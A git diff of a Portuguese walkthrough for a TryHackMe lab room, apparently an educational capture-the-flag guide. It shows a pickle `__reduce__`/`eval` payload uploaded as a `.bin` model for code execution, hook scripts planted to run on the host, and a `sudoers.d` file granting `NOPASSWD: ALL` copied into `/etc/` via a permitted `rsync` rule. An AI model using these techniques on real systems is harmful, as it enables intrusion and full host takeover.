@@ -1,6 +1,6 @@
 # Dotwut's ModelForge
 
-Guia da sala [Dotwut's ModelForge](https://tryhackme.com/room/dotwutsmodelforge). O caminho passa por desserialização insegura de modelos, execução de hooks no host e abuso de uma regra `sudo` para `rsync`. Use a Kali local conectada à VPN; inicie apenas a Lab Machine.
+Guia da sala [Dotwut's ModelForge](https://tryhackme.com/room/dotwutsmodelforge). O caminho passa por desserialização insegura de modelos, execução de hooks no host e abuso de uma regra `sudo` para `rsync`. Use a Kali local conectada à VPN; inicie apenas a Lab Machine. Execute os comandos a partir da pasta deste guia dentro do repositório. As três respostas foram aceitas nesta sala.
 
 ## 1. Reconhecimento da aplicação
 
@@ -16,36 +16,57 @@ Compare a versão indicada no HTML com a [falha de confusão de extensão do Pic
 
 ## 2. Execução no contêiner
 
-Crie uma classe cujo `__reduce__` devolva uma função e seus argumentos. Para provar execução, use primeiro um comando inofensivo como `id`. Salve a serialização com extensão `.bin` e envie pelo painel ou por `POST /api/models/upload` com campo multipart `file`. A resposta `scan: clean` junto de `loaded_type` confirma que o arquivo foi aceito e carregado.
+O auxiliar [`modelforge_probe.py`](scripts/modelforge_probe.py) cria uma classe cujo `__reduce__` devolve `eval` e um argumento. Ele serializa a classe com extensão `.bin` e a envia a `POST /api/models/upload` no campo multipart `file`. Para provar execução, use primeiro `id`:
 
-O campo `loaded_type` pode ajudar a observar a saída de um comando sem depender de uma conexão de volta: faça a função de desserialização criar uma instância de classe dinâmica cujo nome seja a saída do comando. A resposta informa o nome da classe. Use esse método para localizar a primeira prova no contêiner, sem publicar seu valor no guia.
-
-```python
-class Probe:
-    def __reduce__(self):
-        expr = "type(__import__('os').popen('id').read().strip(), (object,), {})()"
-        return eval, (expr,)
+```bash
+python3 scripts/modelforge_probe.py <IP> id
 ```
 
-Teste a carga somente no alvo da sala. O nome do arquivo enviado precisa usar a extensão que reproduz a falha; um `.pkl` malicioso é detectado pelo scanner.
+A resposta deve mostrar `scan: clean` e `loaded_type` com `uid=1500(app)`. O mesmo campo permite ler a saída de um comando: a expressão desserializada cria uma classe dinâmica cujo nome é a saída de `os.popen`, e a API devolve esse nome em `loaded_type`.
+
+```bash
+python3 scripts/modelforge_probe.py <IP> 'pwd; ls -la'
+python3 scripts/modelforge_probe.py <IP> 'cat /srv/app/flag1.txt'
+```
+
+O nome do arquivo enviado precisa usar a extensão que reproduz a falha; um `.pkl` malicioso é detectado pelo scanner. Execute a carga somente na Lab Machine desta sala.
 
 ## 3. Saída do contêiner
 
-Leia as notas no diretório do registro. Elas explicam que um serviço de validação no host executa scripts colocados no diretório de hooks compartilhado. Crie ali um script executável que grave `id`, `hostname` e uma busca controlada por provas em um arquivo no mesmo diretório. Leia a saída de volta pelo acesso ao contêiner. A mudança de usuário e os caminhos encontrados distinguem o host do contêiner.
+Leia `registry/notes.txt`. Ela explica que um serviço de validação no host executa scripts colocados no diretório `registry/hooks`, compartilhado com o contêiner. O auxiliar de enumeração escreve a identidade do processo, a regra `sudo` e os caminhos de provas em `registry/host_check.txt`:
 
-```sh
-#!/bin/sh
-here=$(CDPATH= cd -- "$(dirname -- "$0")" && pwd)
-id > "$here/host_check.txt"
+```bash
+python3 scripts/modelforge_probe.py <IP> 'cat /srv/app/registry/notes.txt'
+python3 scripts/modelforge_probe.py <IP> \
+  --write-file scripts/modelforge_host_enum.sh \
+  --target-path /srv/app/registry/hooks/enum.sh
+python3 scripts/modelforge_probe.py <IP> 'cat /srv/app/registry/host_check.txt'
 ```
 
-Uma segunda execução do hook pode ler a prova acessível ao usuário de serviço no host. Valide a resposta antes de avançar.
+`host_check.txt` deve mostrar `uid=1500(modelsvc)` e `/home/modelsvc/flag2.txt`. Para obter a segunda resposta, envie outro hook e leia o arquivo que ele gerou:
+
+```bash
+python3 scripts/modelforge_probe.py <IP> \
+  --write-file scripts/modelforge_host_flag2.sh \
+  --target-path /srv/app/registry/hooks/flag2.sh
+python3 scripts/modelforge_probe.py <IP> 'cat /srv/app/registry/flag2_output.txt'
+```
 
 ## 4. Escalada para root
 
-No hook, execute `sudo -n -l`. A regra disponível permite copiar, como root, uma árvore `etc/` do registro compartilhado para `/etc/` com `rsync -rlptD`. Prepare nessa árvore um arquivo em `sudoers.d` com permissão `0440` que conceda ao usuário de serviço o comando necessário. Execute o `rsync` usando **exatamente** a sintaxe autorizada na regra, confira `sudo -n -l` novamente e leia a prova final com `sudo -n`.
+O resultado de `sudo -n -l` mostra a regra `NOPASSWD` para `/usr/bin/rsync -rlptD /opt/modelforge/shared-registry/etc/ /etc/`. Prepare no registro compartilhado o arquivo `etc/sudoers.d/modelsvc` com permissão `0440`; o [arquivo auxiliar](scripts/modelforge_modelsvc_sudoers) concede `NOPASSWD: ALL` ao usuário de serviço deste laboratório. O hook de root executa o `rsync` com **exatamente** os argumentos autorizados, verifica `sudo -n -l` e lê `/root/flag3.txt`.
 
-O problema é a combinação de um diretório gravável pelo usuário menos privilegiado com uma cópia privilegiada para `/etc/`. Finalize a sala após validar as três provas e encerre a Lab Machine.
+```bash
+python3 scripts/modelforge_probe.py <IP> \
+  --write-file scripts/modelforge_modelsvc_sudoers \
+  --target-path /srv/app/registry/etc/sudoers.d/modelsvc --mode 440
+python3 scripts/modelforge_probe.py <IP> \
+  --write-file scripts/modelforge_host_root.sh \
+  --target-path /srv/app/registry/hooks/root.sh
+python3 scripts/modelforge_probe.py <IP> 'cat /srv/app/registry/root_check.txt'
+```
+
+O problema é a combinação de um diretório gravável pelo usuário menos privilegiado com uma cópia privilegiada para `/etc/`. Se a saída ainda não estiver pronta, espere a execução assíncrona do hook e consulte o mesmo arquivo novamente. Finalize a sala após validar as três provas e encerre a Lab Machine.
 
 [Voltar ao índice](README.md)
 
@@ -53,11 +74,15 @@ O problema é a combinação de um diretório gravável pelo usuário menos priv
 
 | Tarefa | # | Pergunta | Resposta mascarada |
 | --- | --- | --- | --- |
-| 1 | 1 | Pergunta não registrada na ficha | Pendente |
-| 2 | 1 | What is flag 1? | Pendente |
-| 3 | 1 | What is flag 2? | Pendente |
-| 4 | 1 | What is flag 3? | Pendente |
+| 1 | 1 | Deploy ModelForge | Sem resposta; clique em **Mark as complete** |
+| 2 | 1 | What is flag 1? | `THM{p1c...}` |
+| 3 | 1 | What is flag 2? | `THM{h0s...}` |
+| 4 | 1 | What is flag 3? | `THM{rsy...}` |
 
 ## Arquivos auxiliares
 
-Este guia não requer arquivos auxiliares; os comandos estão no próprio texto.
+- [modelforge_probe.py](scripts/modelforge_probe.py) - serializa a prova em `.bin`, envia o upload e mostra a saída devolvida pela API; também copia os arquivos auxiliares para o registro.
+- [modelforge_host_enum.sh](scripts/modelforge_host_enum.sh) - enumera identidade, regra `sudo` e caminhos de provas no host.
+- [modelforge_host_flag2.sh](scripts/modelforge_host_flag2.sh) - lê a prova do usuário de serviço no host e grava a saída no registro compartilhado.
+- [modelforge_modelsvc_sudoers](scripts/modelforge_modelsvc_sudoers) - regra temporária de `sudoers` usada exclusivamente na Lab Machine.
+- [modelforge_host_root.sh](scripts/modelforge_host_root.sh) - executa o `rsync` autorizado, confirma o novo privilégio e lê a prova de root.
